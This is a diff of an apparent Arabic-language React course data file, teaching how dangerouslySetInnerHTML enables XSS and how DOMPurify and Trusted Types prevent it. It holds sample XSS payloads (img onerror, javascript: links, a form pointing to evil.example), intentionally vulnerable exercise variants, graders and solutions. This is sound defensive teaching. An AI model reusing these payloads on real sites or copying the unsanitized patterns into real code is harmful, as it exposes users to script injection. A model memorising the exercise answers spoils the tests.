@@ -10056,188 +10056,707 @@ export default function App() {
         {
           cmd: "dangerouslySetInnerHTML",
           title: "اعرض HTML جاي من CMS أو محرر نصوص من غير ما تفتح ثغرة XSS",
-          desc: R`React بتعمل escape لأي نص، فـ [[{article.body}]] لو فيه [[<h2>]] هيظهر كنص حرفيًا. لو المحتوى HTML فعلًا (من CMS، أو محرر زي TipTap، أو Markdown اتحوّل)، [[dangerouslySetInnerHTML={{ __html: html }}]] بيحطه في الـ DOM كما هو. والاسم مقصود: أي [[<script>]] أو [[onerror]] أو [[javascript:]] جوه الـ HTML ده هيشتغل على موقعك.
+          learn: R`تعرض مقال جاي HTML من محرر نصوص بعد ما تنضّفه، وتقفل الباب بـ Trusted Types لو حد نسي. وتعرف امتى متحتاجش HTML أصلًا.`,
+          out: R`[[ArticleBody]] بـ DOMPurify في مشروعك، وصفحة المتصفح نفسه بيرفض فيها أي HTML متنضّفش.`,
+          pre: [{ to: "js/innerHTML هي الباب", why: R`نفس الثغرة من غير React` }, { to: "react/useMemo و useCallback", why: R`التنضيف مرة لكل نص` }],
+          desc: R`React بتعرض أي نص على إنه نص، فـ [[<h2>]] جوه مقال بتبان حروف. [[dangerouslySetInnerHTML]] بتدخّله للمتصفح HTML زي ما هو، بكل اللي فيه. فقبلها لازم تنضيف بمكتبة زي DOMPurify.`,
+          example: R`import { useState } from 'react'
 
-القاعدة: عمرك ما تحط HTML مش انت كاتبه من غير تنضيف. [[DOMPurify.sanitize(html)]] بيشيل أي حاجة ممكن تشغّل كود ويسيب التنسيق.`,
-          example: R`import DOMPurify from 'dompurify'
-import { useMemo } from 'react'
+const notes = ['السكر <fasting> 110', '<b>حساسية</b> من البنسلين']
 
-export function ArticleBody({ html }: { html: string }) {
-  const clean = useMemo(() => DOMPurify.sanitize(html, { USE_PROFILES: { html: true }, FORBID_TAGS: ['style', 'form'] }), [html])
-  return <div className="prose" dangerouslySetInnerHTML={{ __html: clean }} />
+function toMarkup(html) {
+  return { __html: html }
 }
-// الدخل:  <h2>Hi</h2><img src=x onerror="alert(1)"><script>alert(2)</script><a href="javascript:alert(3)">x</a>
-// الناتج: <h2>Hi</h2><img src="x"><a>x</a>`,
-          try: R`[[npm i dompurify]]، وارسم ArticleBody بالدخل اللي في التعليق مرة من غير sanitize ومرة بيه، وشوف في Elements الفرق (ومن غيره هيطلع alert). بعدين خلي كل الروابط تفتح في تاب جديد بأمان: [[DOMPurify.addHook('afterSanitizeAttributes', ...)]] يحط [[target="_blank"]] و [[rel="noopener noreferrer"]] على أي [[<a>]].`,
+
+export default function App() {
+  const [raw, setRaw] = useState(false)
+
+  return (
+    <main>
+      <label><input type="checkbox" checked={raw} onChange={e => setRaw(e.target.checked)} /> اعرضه HTML</label>
+      {notes.map(n => (raw ? <p key={n} dangerouslySetInnerHTML={toMarkup(n)} /> : <p key={n}>{n}</p>))}
+    </main>
+  )
+}`,
+          try: R`علّم على المربع وشوف **الاتنين** حصل فيهم إيه: التانية بقت أحسن، والأولى؟`,
           flag: "script",
           deep: {
-            why: R`المحتوى الغني جاي من حتت كتير: مقالات من CMS، ووصف منتج كتبه تاجر في لوحة أدمن، وتعليقات فيها تنسيق، وإيميلات بتتعرض في التطبيق. لو أي حد من دول قدر يحط [[<img onerror>]]، الكود بتاعه هيشتغل في متصفح كل زائر: يسرق الـ session، أو يغيّر الصفحة، أو يبعت طلبات باسم المستخدم (Stored XSS، تاب الأمان).`,
-            how: R`[[dangerouslySetInnerHTML]] بيعمل [[element.innerHTML = __html]]. المتصفح مش بيشغّل [[<script>]] اللي بيتحط بـ innerHTML، بس بيشغّل event handlers ([[onerror]] و [[onload]]) وروابط [[javascript:]] لما حد يدوس، و [[<iframe srcdoc>]] وحاجات تانية كتير. عشان كده فلترة [[<script>]] بـ regex مش حماية.
-
-DOMPurify بيعمل parse للـ HTML بـ DOM المتصفح نفسه، ويمشي على كل عنصر وخاصية ويشيل أي حاجة مش في الـ allowlist: الـ event handlers كلها، و [[javascript:]] في الروابط، و [[<script>]] و [[<iframe>]] و [[<object>]]. و [[USE_PROFILES: { html: true }]] بيسمح بـ HTML بس (من غير SVG و MathML)، و [[FORBID_TAGS]] بيقفل حاجات زيادة ([[<style>]] ممكن يغيّر شكل الصفحة كلها، و [[<form>]] ممكن يعمل phishing). الـ [[style]] كـ attribute بيعدّي افتراضيًا، فلو مش عايزه [[FORBID_ATTR: ['style']]].
-
-الـ [[useMemo]] عشان الـ sanitize مش رخيص على HTML كبير، ومفيش داعي يتعاد مع كل render للأب.
-
-DOMPurify محتاج DOM، ففي Next.js (Server Component أو SSR) استخدم [[isomorphic-dompurify]] (بيستخدم jsdom على السيرفر)، أو نضّف مرة واحدة وقت الحفظ وخزّن النسخة النضيفة. الأأمن الاتنين: وقت الحفظ ووقت العرض، لأن المحتوى القديم في الداتابيز ممكن يكون اتحفظ قبل ما تضيف الحماية.
-
-والبدايل الأحسن لو تقدر: Markdown بمكتبة بتطلّع React elements (react-markdown، ومبتستخدمش innerHTML أصلًا)، أو المحرر يخزّن JSON (TipTap و Lexical) وانت ترسمه components.`,
-            when: R`HTML جاي من CMS أو محرر نصوص أو API خارجي أو إيميلات. ولو HTML ثابت انت كاتبه في الكود، مفيش داعي لـ dangerouslySetInnerHTML أصلًا: اكتبه JSX.`,
-            mistakes: R`[[dangerouslySetInnerHTML={{ __html: post.body }}]] من غير sanitize «عشان الأدمن بس اللي بيكتب»: حساب أدمن واحد اتسرق ويبقى كل زائر في خطر. و regex بيشيل [[<script>]] وتفتكر ده كفاية. و sanitize وقت الحفظ بس. وتحط [[<script>]] بتاع widget خارجي بـ dangerouslySetInnerHTML ومستغرب إنه مش شغال: innerHTML مبيشغّلش scripts، استخدم [[<script>]] بـ effect أو [[next/script]]. و CSP (Content-Security-Policy) غايب: ده خط الدفاع التاني لو حاجة عدّت (تاب الأمان). وسؤال انترفيو: «React بتحمي من XSS؟» أيوة للنصوص في JSX، ولأ في dangerouslySetInnerHTML و [[href]] بقيمة من المستخدم ([[javascript:]]) و [[ref.current.innerHTML]].`
+            why: R`المقالات، ووصف المنتجات، والملحوظات من محرر نصوص بتتخزّن HTML. أي حد يقدر يكتب هناك، أو يسرق حساب حد بيكتب هناك، كوده هيشتغل في متصفح كل واحد فتح الصفحة. اسمها XSS.`,
+            how: R`React بتحط القيمة في [[element.innerHTML]] من غير ما تبص فيها. المتصفح بيقراها ويركّب أي [[onerror]] أو رابط [[javascript:]] لقاه. DOMPurify بيقراها قبله، ويسيب اللي في قايمة المسموح بس.`,
+            when: R`لما المصدر HTML فعلًا ومش هتعرف تغيّره. النص العادي [[{note}]]. و Markdown ليه مكتبات بتطلّع elements.`,
+            mistakes: R`تشيل [[<script>]] بـ regex: اللي بيشتغل هو [[onerror]] (قسم ١). تثق في المحتوى عشان «الأدمن بس اللي بيكتب». تنضّفه وترجّع تعدّل في الـ string بعدها. تنضّف وقت الحفظ بس، والقديم لسه في الداتابيز.`
           },
-          teach: R`## الفكرة: نضّف الأول، وبعدين حطه في الـ DOM
+          teach: R`## المشكلة: ملحوظة غيّرت اسم المريض
 
-[[ArticleBody]] بياخد HTML جاي من برا (CMS أو محرر)، ينضّفه بـ DOMPurify من أي حاجة ممكن تشغّل كود، وبعدين يحطه في الصفحة بـ [[dangerouslySetInnerHTML]]. التعليقين تحت المثال بيوروا الدخل والناتج.
+الدكتور بيكتب الملحوظة في محرر نصوص، فبتوصل HTML. حد كتب في آخرها حاجة:
 
-اتشغّل في Vite 8.3 + React 19.3 + dompurify 3.4 في Chrome headless: مرة حطينا الدخل من غير تنضيف، ومرة بـ ArticleBody، ومسكنا أي [[alert]] بيطلع، ودوسنا على اللينك.
+~~~react 200 App.jsx
+const note = 'يعيد <b>الأشعة</b> بعد شهر. ' +
+  '<img src="" onerror="document.querySelector(\'h3\').textContent = \'مريض تاني خالص\'">'
+
+export default function App() {
+  return (
+    <main>
+      <h3>سلمى حسن</h3>
+      <p>{note}</p>
+      <hr />
+      <p dangerouslySetInnerHTML={{ __html: note }} />
+    </main>
+  )
+}
+~~~
+
+فوق الخط: نص، والعلامات باينة حروف. وتحته: [[<b>]] شغالة، والسطر المدسوس شغال هو كمان، وغيّر العنوان. نفس السطر كان يقدر يعمل أي حاجة صفحتك بتقدر تعملها، وباسم اللي فاتحها.
 
 ---
 
-## ١. الـ imports
+## ١. إيه اللي بيشتغل؟
 
-~~~text المثال
+حطينا كل واحدة من دول جوه [[__html]]، في Chrome 159:
+
+| اللي جوه الـ HTML | اشتغل؟ |
+|---|---|
+| [[<script>…</script>]] | لأ. المتصفح مبيشغّلش scripts جاية من [[innerHTML]] |
+| [[<img src="" onerror="…">]] | أيوه، من غير ما حد يلمس حاجة |
+| [[<a href="javascript:…">]] | أيوه، مع الدوسة |
+| [[<iframe srcdoc="<script>…">]] | أيوه |
+
+يعني اللي بيشيل [[<script>]] بـ [[replace]] شال الوحيدة اللي مكانتش بتشتغل. فيه عشرات الطرق غير دول، ومحدش بيعدّهم بإيده.
+
+---
+
+## ٢. نضّفه: DOMPurify
+
+في [[react-lab]]:
+
+~~~bash
+npm i dompurify
+~~~
+
+~~~jsx src/ArticleBody.jsx
 import DOMPurify from 'dompurify'
 import { useMemo } from 'react'
+
+const allowed = {
+  USE_PROFILES: { html: true },
+  FORBID_TAGS: ['style', 'form'],
+  FORBID_ATTR: ['style'],
+}
+
+function toMarkup(html) {
+  return { __html: DOMPurify.sanitize(html, allowed) }
+}
+
+export function ArticleBody({ html }) {
+  const markup = useMemo(() => toMarkup(html), [html])
+  return <div dangerouslySetInnerHTML={markup} />
+}
 ~~~
 
-- [[dompurify]]: المكتبة ([[npm i dompurify]]). الـ default export اسمه [[DOMPurify]].
-
-## ٢. التنضيف
-
-~~~text المثال
-const clean = useMemo(() => DOMPurify.sanitize(html, { USE_PROFILES: { html: true }, FORBID_TAGS: ['style', 'form'] }), [html])
+~~~text داخل، وطالع
+<h2>كشف</h2><img src="x" onerror="…">      →  <h2>كشف</h2><img src="x">
+<a href="javascript:…">هنا</a>             →  <a>هنا</a>
+<script>…</script><p style="color:red">أ    →  <p>أ</p>
 ~~~
 
-من جوه لبرة:
+- DOMPurify بيشتغل بقايمة **المسموح**، مش الممنوع. أي حاجة مش عارفها بتتشال.
+- لوحده بيسيب [[<style>]] و [[<form>]] و [[style="…"]]. مش بتشغّل كود، بس [[<style>]] تقدر تخبّي الصفحة، و [[<form>]] تقدر تعمل خانة باسورد مزيّفة. فمنعناهم.
+- [[{ __html }]] بتتعمل في [[toMarkup]]، جنب التنضيف. فأي [[__html]] في الكود تلاقي جنبها [[sanitize]]. لو اتكتبت في الـ JSX، حد هيبعت فيها string من أي مكان.
+- آخر خطوة. لو زوّدت على الـ string بعد التنضيف، فتحت الباب تاني.
 
-- [[DOMPurify.sanitize(html, options)]]: بيعمل parse للـ HTML بالـ DOM بتاع المتصفح نفسه، ويمشي على كل عنصر وكل attribute، ويشيل أي حاجة مش في قايمة المسموح (allowlist). بيرجّع نص HTML نضيف.
-- [[USE_PROFILES: { html: true }]]: اسمح بعناصر HTML بس، من غير SVG و MathML.
-- [[FORBID_TAGS: ['style', 'form']]]: اقفل كمان [[<style>]] (ممكن يغيّر شكل الصفحة كلها) و [[<form>]] (ممكن يتعمل منه فورم مزيّف بيسرق باسورد).
-- [[useMemo(() => ..., [html])]]: احسب التنضيف مرة لكل [[html]] جديد، مش مع كل render.
-
-## ٣. الحطّ في الـ DOM
-
-~~~text المثال
-return <div className="prose" dangerouslySetInnerHTML={{ __html: clean }} />
-~~~
-
-- [[className]]: الـ [[class]] بتاع HTML ([[class]] كلمة محجوزة في JavaScript). [[prose]] اسم class بتاع Tailwind Typography لتنسيق المقالات.
-- [[dangerouslySetInnerHTML]]: React عادة بتعمل escape لأي نص، فـ [[<h2>]] بيظهر حروف. ده بيقولها «حط الـ HTML ده زي ما هو»، وهو بيعمل [[div.innerHTML = clean]].
-- [[{{ __html: clean }}]]: القوس الخارجي JSX، والداخلي object فيه مفتاح اسمه [[__html]]. الشكل الغريب ده مقصود، عشان محدش يكتبه بالغلط.
-- الـ div لازم يبقى من غير children، الـ HTML هو المحتوى.
+والسيرفر ينضّف هو كمان وقت الحفظ. بس متشيلش التنضيف ده: القديم في الداتابيز لسه زي ما هو.
 
 ---
 
-## ٤. الدخل المسموم
+## ٣. لو حد نسي: Trusted Types
 
-~~~text الدخل
-<h2>Hi</h2><img src=x onerror="alert(1)"><script>alert(2)</script><a href="javascript:alert(3)">x</a>
+زميلك كتب [[__html: comment.body]] ونسي. عايز المتصفح نفسه يرفض. سطر في [[<head>]] بتاع [[index.html]]:
+
+~~~html index.html
+<meta http-equiv="Content-Security-Policy" content="require-trusted-types-for 'script'" />
 ~~~
 
-| الحتة | بتعمل إيه |
-|---|---|
-| [[<img src=x onerror="...">]] | الصورة [[x]] مش موجودة، فالمتصفح بينادي [[onerror]]: الكود بيشتغل لوحده من غير ما حد يدوس |
-| [[<script>]] | سكريبت عادي |
-| [[href="javascript:..."]] | لينك بيشغّل كود لما حد يدوس عليه |
+من دلوقتي [[innerHTML]] مبتقبلش string خالص. حتى [[ArticleBody]] النضيفة بتقع:
 
-### من غير تنضيف
-
-~~~text الناتج (Chrome)
-ALERT 1
-innerHTML: <h2>Hi</h2><img src="x" onerror="alert(1)"><script>alert(2)</script><a href="javascript:alert(3)">x</a>
-(دوسة على اللينك)
-ALERT 3
+~~~text الـ Console
+Failed to set the 'innerHTML' property on 'Element': This document requires 'TrustedHTML' assignment.
 ~~~
 
-- [[alert(1)]] اشتغل لوحده أول ما الصفحة اتفتحت (الـ onerror).
-- [[alert(2)]] **مشتغلش**: المتصفح مبيشغّلش [[<script>]] اللي بيتحط بـ innerHTML. عشان كده شيل الـ script بـ regex مش حماية: الـ onerror عدّى.
-- [[alert(3)]] اشتغل مع الدوسة.
+DOMPurify بيعرف يرجّع النوع ده. سطر في [[allowed]]:
 
-بدل [[alert]] ده ممكن يبقى كود بيبعت الـ cookies أو الـ token لسيرفر حد تاني.
-
-### بـ ArticleBody
-
-~~~text الناتج (Chrome)
-innerHTML: <h2>Hi</h2><img src="x"><a>x</a>
-(دوسة على اللينك: ولا alert)
+~~~jsx src/ArticleBody.jsx
+  RETURN_TRUSTED_TYPE: true,
 ~~~
 
-الـ [[onerror]] اتشال، والـ [[<script>]] اتشال، والـ [[href="javascript:..."]] اتشال. والتنسيق ([[<h2>]] والصورة واللينك) فضل.
+[[ArticleBody]] رجعت، واللي نسي بيقع قدامك في التطوير، مش عند الناس. React بتعدّي القيمة زي ما هي من 19.3. قبلها كانت بتحوّلها string، فالمتصفح كان بيرفضها.
 
-### حاجات تانية في نفس الإعدادات
-
-~~~text الدخل
-<p style="color:red">styled</p><style>body{display:none}</style><form action="https://evil.example"><input name="pw"></form><svg><circle r="5"/></svg>
-~~~
-
-~~~text الناتج (بعد التنضيف)
-<p style="color:red">styled</p><input name="pw">
-~~~
-
-- [[style]] كـ attribute عدّى (مسموح افتراضيًا). لو مش عايزه: [[FORBID_ATTR: ['style']]].
-- [[<style>]] و [[<form>]] اتشالوا ([[FORBID_TAGS]])، بس الـ [[<input>]] اللي كان جوه الفورم فضل: الـ tag بيتشال ومحتواه بيفضل.
-- الـ SVG اتشال كله ([[USE_PROFILES: { html: true }]]).
+جرّبت؟ شيل سطر الـ [[<meta>]]. في موقع حقيقي بيتبعت header من السيرفر، ولازم كل مكتبة عندك تكون جاهزة له.
 
 ---
 
-## ٥. الـ solCode: hook للروابط
+## ٤. محتاج HTML أصلًا؟
 
-~~~text solCode
-DOMPurify.addHook('afterSanitizeAttributes', node => {
-  if (node.tagName === 'A' && node.getAttribute('href')) {
-    node.setAttribute('target', '_blank')
-    node.setAttribute('rel', 'noopener noreferrer')
-  }
-})
-~~~
-
-- [[addHook(name, fn)]]: دالة بتتنادى على كل عنصر في مرحلة معينة. [['afterSanitizeAttributes']]: بعد ما DOMPurify شال الـ attributes الخطر، فاللي باقي آمن.
-- [[node.tagName === 'A']]: اسم العنصر بحروف كبيرة في DOM الـ HTML.
-- [[node.getAttribute('href')]]: لو اللينك فاضل ليه href (اللي كان [[javascript:]] اتشال خلاص فمش هيعدّي هنا).
-- [[target="_blank"]]: افتح في تاب جديد. و [[rel="noopener noreferrer"]]: الصفحة الجديدة متقدرش توصل لصفحتك عن طريق [[window.opener]]، ومتعرفش جاية منين.
-- الـ hook بيتسجّل مرة واحدة، برا أي component.
-
-~~~text الناتج (console.log في Chrome)
-<h2>Hi</h2><img src="x"><a>x</a><a href="https://example.com" target="_blank" rel="noopener noreferrer">ok</a>
-~~~
-
-اللينك السليم خد الـ attributes، واللينك اللي كان [[javascript:]] فضل [[<a>x</a>]] من غير حاجة.
+- **نص بسطور**: [[{note}]] و [[white-space: pre-line]] في CSS.
+- **كلمة متعلّمة جوه نص**: [[split]]، و [[<mark>]] في JSX.
+- **Markdown**: مكتبة [[react-markdown]] بتطلّع elements، من غير [[innerHTML]].
+- **محرر انت اللي مختاره**: خزّن JSON، وارسمه components.
 
 ---
 
 ## الخلاصة
 
-| الحاجة | من غير تنضيف | بـ DOMPurify |
-|---|---|---|
-| [[onerror]] و [[onload]] | بيشتغلوا لوحدهم | بيتشالوا |
-| [[<script>]] بـ innerHTML | مبيشتغلش، بس فاضل في الصفحة | بيتشال |
-| [[href="javascript:..."]] | بيشتغل مع الدوسة | بيتشال |
-| [[<style>]] و [[<form>]] | بيتحطوا | بيتشالوا بـ [[FORBID_TAGS]] |
+- [[{text}]] آمنة. [[dangerouslySetInnerHTML]] بتشغّل اللي جواها.
+- [[sanitize]] آخر خطوة، و [[__html]] جنبها.
+- [[require-trusted-types-for]] بيمسك اللي نسي.
 
-- [[dangerouslySetInnerHTML]] = [[innerHTML]]: عمره ما ياخد HTML مش انت كاتبه من غير [[sanitize]].
-- على السيرفر (SSR) محتاج [[isomorphic-dompurify]]، والأأمن تنضّف وقت الحفظ ووقت العرض.`,
+---
+
+## للرجوع
+
+### الشكل
+
+object فيه [[__html]] بس، والقيمة string أو [[TrustedHTML]]. لو بعت string على طول:
+
+~~~text
+$__btprops.dangerouslySetInnerHTML$__bt must be in the form $__bt{__html: ...}$__bt. Please visit https://react.dev/link/dangerously-set-inner-html for more information.
+~~~
+
+والعنصر ده ميبقاش ليه [[children]]:
+
+~~~text
+Can only set one of $__btchildren$__bt or $__btprops.dangerouslySetInnerHTML$__bt.
+~~~
+
+### المتصفح بينضّف لوحده
+
+[[element.setHTML(html)]] في Chrome 159 بتنضّف من غير مكتبة. مش في كل المتصفحات، راجع MDN قبل ما تستغنى عن DOMPurify.
+
+### أبواب تانية لنفس الثغرة
+
+[[ref.current.innerHTML = …]]، و [[<iframe srcDoc={…}>]]. نفس القاعدة: نضيف الأول.`,
           lines: [
-            R`مكتبة بتنضّف HTML: بتشيل [[<script>]] والـ attributes زي [[onerror]] و [[onclick]] واللينكات اللي بتبدأ بـ [[javascript:]]، يعني أي حاجة تقدر تشغّل كود في صفحتك (XSS)، وتسيب التنسيق العادي زي [[<p>]] و [[<b>]].`,
-            R`[[useMemo]] عشان التنضيف (شغل تقيل لو الـ HTML كبير) ميتعادش مع كل render للـ component، ويتعاد بس لما الـ HTML نفسه يتغير.`,
-            R`component بيعرض HTML جاي من برّه (CMS أو rich text editor أو API). React عادةً بيعمل escape لأي نص، فلو كتبت [[{html}]] هتشوف الـ tags مكتوبة كنص، وعشان كده محتاجين الطريقة اللي تحت.`,
-            R`[[sanitize]] بترجّع نسخة آمنة من الـ HTML. [[USE_PROFILES: { html: true }]] بيسمح بـ HTML بس (من غير SVG ولا MathML)، و [[FORBID_TAGS]] بيشيل كمان [[style]] (يقدر يغيّر شكل الصفحة كلها) و [[form]] (يقدر يعمل فورم مزيف يبعت بيانات لسيرفر تاني)؛ لاحظ إن الـ tag نفسه بيتشال وأولاده بيفضلوا. والـ deps فيها [[html]] بس، فالتنضيف يتعاد لما ييجي HTML جديد.`,
-            R`[[dangerouslySetInnerHTML]] بيحط الـ HTML في الـ div زي [[innerHTML]] من غير escape، والاسم مخوّف بقصد عشان تفكر قبل ما تستخدمه. لازم يتبعت object فيه [[__html]] (عشان كده القوسين مزدوجين: واحد للـ JSX وواحد للـ object)، والـ div ده مينفعش يبقى ليه children. بنبعت [[clean]] بس، عمرك ما تبعت [[html]] الأصلي. و [[className="prose"]] class للتنسيق، و [[className]] بدل [[class]] لأن [[class]] كلمة محجوزة في JS.`,
-            R`قفلة [[ArticleBody]].`,
+            R`هنحتاج مربع يبدّل بين الطريقتين.`,
+            R`واحدة فيها علامتين عاديين، وواحدة HTML بجد.`,
+            R`بتلف النص في الشكل اللي React عايزاه.`,
+            R`مفتاحها لازم يبقى [[__html]]. وهنا من غير تنضيف: نصوص انت كاتبها.`,
+            R`قفلة [[toMarkup]].`,
+            R`الشاشة نفسها.`,
+            R`نص ولا HTML؟ بنبدأ بالنص.`,
+            R`من هنا شكل الصفحة.`,
+            R`العنصر اللي حوالين الكل.`,
+            R`المربع اللي بيبدّل.`,
+            R`نفس الملحوظة: مرة للمتصفح يفسّرها، ومرة حروف.`,
+            R`قفلة العنصر.`,
+            R`قفلة القوس بتاع [[return]].`,
+            R`قفلة [[App]].`
           ],
-          sol: R`من غير sanitize: الـ alert بيطلع (من [[onerror]] بتاع الصورة، مش من الـ script اللي innerHTML مبيشغّلوش)، ودوسة على اللينك بتطلّع alert تالت. بالـ sanitize الـ Elements فيها بالظبط [[<h2>Hi</h2><img src="x"><a>x</a>]]: الـ onerror والـ script والـ javascript: اتشالوا، والـ h2 فضل (متجرّب في jsdom).
+          practice: [
+            { lvl: "سريع", t: R`**آمن ولا لأ؟** المتغيرات كلها كاتبها مستخدم. ولو لأ، إيه الحل؟ (من قسم ١ و ٢ و ٤)
 
-الـ hook بيتسجّل مرة واحدة برا الـ component، وبعدها كل الروابط في أي HTML متنضف فيها [[target="_blank"]] و [[rel="noopener noreferrer"]].`,
-          solCode: R`import DOMPurify from 'dompurify'
+1. [[<p>{comment}</p>]]
+2. [[<p dangerouslySetInnerHTML={{ __html: comment.replace(/<script.*?<\/script>/g, '') }} />]]
+3. [[<div dangerouslySetInnerHTML={toMarkup(article)} />]]، و [[toMarkup]] بتاعة قسم ٢.
+4. [[{ __html: DOMPurify.sanitize(article) + '<p>' + author + '</p>' }]]
+5. [[<input value={comment} />]]`,
+              done: R`٥ إجابات، واتنين منهم «لأ».`,
+              sol: R`| | | ليه، والحل |
+|---|---|---|
+| 1 | آمن | React بتعرضه نص |
+| 2 | لأ | [[onerror]] لسه موجود. لو تعليق عادي: [[{comment}]] |
+| 3 | آمن | متنضّف، وآخر خطوة |
+| 4 | لأ | [[author]] دخل بعد التنضيف. حطه في JSX جنب المقال: [[<p>{author}</p>]] |
+| 5 | آمن | قيمة خانة، مش HTML |
 
-DOMPurify.addHook('afterSanitizeAttributes', node => {
-  if (node.tagName === 'A' && node.getAttribute('href')) {
-    node.setAttribute('target', '_blank')
-    node.setAttribute('rel', 'noopener noreferrer')
+**الغلطة الشائعة:** تشوف [[DOMPurify]] في السطر فتقول آمن. بص على اللي بعد القوس.` },
+            { lvl: "تطبيق", t: R`**لوّن كلمة البحث من غير HTML.** [[Highlight]] بتبني string وتحطها في [[dangerouslySetInnerHTML]]. وفيه مريض «اسمه» فيه [[onerror]]، وبيشتغل أول ما الصفحة تفتح. اعملها بـ JSX. (من قسم ٤)`,
+              done: R`اكتب «سلم»: متعلّمة في سلمى وسلمان. واسم المريض التالت باين حروف زي ما اتكتب، ومفيش كود بيشتغل.`,
+              work: { react: true, h: 220, file: "App.jsx",
+                start: R`import { useState } from 'react'
+
+const names = ['سلمى حسن', 'كريم سلمان', 'منى <img src="" onerror="document.title = \'اتغيّر\'">']
+
+function Highlight({ text, word }) {
+  const html = word === '' ? text : text.replaceAll(word, '<mark>' + word + '</mark>')
+  return <span dangerouslySetInnerHTML={{ __html: html }} />
+}
+
+export default function App() {
+  const [word, setWord] = useState('')
+
+  return (
+    <main>
+      <input aria-label="دوّر" value={word} onChange={e => setWord(e.target.value)} />
+      <ul>
+        {names.map(n => <li key={n}><Highlight text={n} word={word} /></li>)}
+      </ul>
+    </main>
+  )
+}`,
+                checks: [
+                  { say: R`الاسم الغريب بيتعرض حروف، ومفيش عنصر اتعمل منه`, run: R`const li = () => $$('main li').map(x => x.textContent), marks = () => $$('main mark').map(x => x.textContent); return $$('main li img').length === 0 && li()[2].includes('onerror=') && li()[0] === 'سلمى حسن'` },
+                  { say: R`كلمة البحث متعلّمة`, run: R`const li = () => $$('main li').map(x => x.textContent), marks = () => $$('main mark').map(x => x.textContent); await type($('main input'), 'سلم'); return marks().join() === 'سلم,سلم' && li()[1] === 'كريم سلمان'` },
+                  { say: R`وكل مرة تظهر فيها في نفس الاسم`, run: R`const r = await render(el('main', {}, el('Highlight', { text: 'حسن حسن علي', word: 'حسن' }))); return r.querySelectorAll('mark').length === 2 && r.textContent === 'حسن حسن علي'` },
+                  { say: R`حروف خاصة في البحث: الاسم مبيبوظش`, run: R`const li = () => $$('main li').map(x => x.textContent), marks = () => $$('main mark').map(x => x.textContent); await type($('main input'), '<'); const a = marks().join() === '<' && $$('main li img').length === 0; await type($('main input'), '('); return a && marks().length === 0 && li()[0] === 'سلمى حسن' && errors().length === 0` },
+                  { say: R`والبحث فاضي: ولا علامة`, run: R`const li = () => $$('main li').map(x => x.textContent), marks = () => $$('main mark').map(x => x.textContent); await type($('main input'), 'سلم'); await type($('main input'), ''); return marks().length === 0 && li()[0] === 'سلمى حسن'` }
+                ],
+                bad: [
+                  { why: "بيشيل [[<script>]] بس", code: R`import { useState } from 'react'
+
+const names = ['سلمى حسن', 'كريم سلمان', 'منى <img src="" onerror="document.title = \'اتغيّر\'">']
+
+function Highlight({ text, word }) {
+  const html = word === '' ? text.replace(/<script.*?>/g, '') : text.replaceAll(word, '<mark>' + word + '</mark>')
+  return <span dangerouslySetInnerHTML={{ __html: html }} />
+}
+
+export default function App() {
+  const [word, setWord] = useState('')
+
+  return (
+    <main>
+      <input aria-label="دوّر" value={word} onChange={e => setWord(e.target.value)} />
+      <ul>
+        {names.map(n => <li key={n}><Highlight text={n} word={word} /></li>)}
+      </ul>
+    </main>
+  )
+}` },
+                  { why: "بيبدّل [[<]] في الاسم، وكلمة البحث نفسها لسه بتدخل", code: R`import { useState } from 'react'
+
+const names = ['سلمى حسن', 'كريم سلمان', 'منى <img src="" onerror="document.title = \'اتغيّر\'">']
+
+function Highlight({ text, word }) {
+  const safe = text.replaceAll('<', '&lt;')
+  const html = word === '' ? safe : safe.replaceAll(word, '<mark>' + word + '</mark>')
+  return <span dangerouslySetInnerHTML={{ __html: html }} />
+}
+
+export default function App() {
+  const [word, setWord] = useState('')
+
+  return (
+    <main>
+      <input aria-label="دوّر" value={word} onChange={e => setWord(e.target.value)} />
+      <ul>
+        {names.map(n => <li key={n}><Highlight text={n} word={word} /></li>)}
+      </ul>
+    </main>
+  )
+}` },
+                  { why: "regex من كلام المستخدم: قوس واحد بيوقّعها", code: R`import { useState } from 'react'
+
+const names = ['سلمى حسن', 'كريم سلمان', 'منى <img src="" onerror="document.title = \'اتغيّر\'">']
+
+function Highlight({ text, word }) {
+  if (word === '') return text
+  const parts = text.split(new RegExp(word))
+  return parts.map((part, i) => (
+    <span key={i}>{i > 0 && <mark>{word}</mark>}{part}</span>
+  ))
+}
+
+export default function App() {
+  const [word, setWord] = useState('')
+
+  return (
+    <main>
+      <input aria-label="دوّر" value={word} onChange={e => setWord(e.target.value)} />
+      <ul>
+        {names.map(n => <li key={n}><Highlight text={n} word={word} /></li>)}
+      </ul>
+    </main>
+  )
+}` },
+                  { why: "أول مرة بس في الاسم", code: R`import { useState } from 'react'
+
+const names = ['سلمى حسن', 'كريم سلمان', 'منى <img src="" onerror="document.title = \'اتغيّر\'">']
+
+function Highlight({ text, word }) {
+  if (word === '') return text
+  const at = text.indexOf(word)
+  const parts = at === -1 ? [text] : [text.slice(0, at), text.slice(at + word.length)]
+  return parts.map((part, i) => (
+    <span key={i}>{i > 0 && <mark>{word}</mark>}{part}</span>
+  ))
+}
+
+export default function App() {
+  const [word, setWord] = useState('')
+
+  return (
+    <main>
+      <input aria-label="دوّر" value={word} onChange={e => setWord(e.target.value)} />
+      <ul>
+        {names.map(n => <li key={n}><Highlight text={n} word={word} /></li>)}
+      </ul>
+    </main>
+  )
+}` }
+                ],
+                also: [R`import { useState } from 'react'
+
+const names = ['سلمى حسن', 'كريم سلمان', 'منى <img src="" onerror="document.title = \'اتغيّر\'">']
+
+function Highlight({ text, word }) {
+  const out = []
+  let rest = text
+  while (word && rest.includes(word)) {
+    const at = rest.indexOf(word)
+    out.push(rest.slice(0, at), <mark key={out.length}>{word}</mark>)
+    rest = rest.slice(at + word.length)
   }
-})
+  return <>{out}{rest}</>
+}
 
-const dirty = '<h2>Hi</h2><img src=x onerror="alert(1)"><script>alert(2)</script><a href="javascript:alert(3)">x</a><a href="https://example.com">ok</a>'
-console.log(DOMPurify.sanitize(dirty, { USE_PROFILES: { html: true } }))
-// <h2>Hi</h2><img src="x"><a>x</a><a href="https://example.com" target="_blank" rel="noopener noreferrer">ok</a>`
+export default function App() {
+  const [word, setWord] = useState('')
+
+  return (
+    <main>
+      <input aria-label="دوّر" value={word} onChange={e => setWord(e.target.value)} />
+      <ul>
+        {names.map(n => <li key={n}><Highlight text={n} word={word} /></li>)}
+      </ul>
+    </main>
+  )
+}`,
+                  R`import { Fragment, useState } from 'react'
+
+const names = ['سلمى حسن', 'كريم سلمان', 'منى <img src="" onerror="document.title = \'اتغيّر\'">']
+
+function Highlight({ text, word }) {
+  if (word === '') return text
+  const parts = text.split(word)
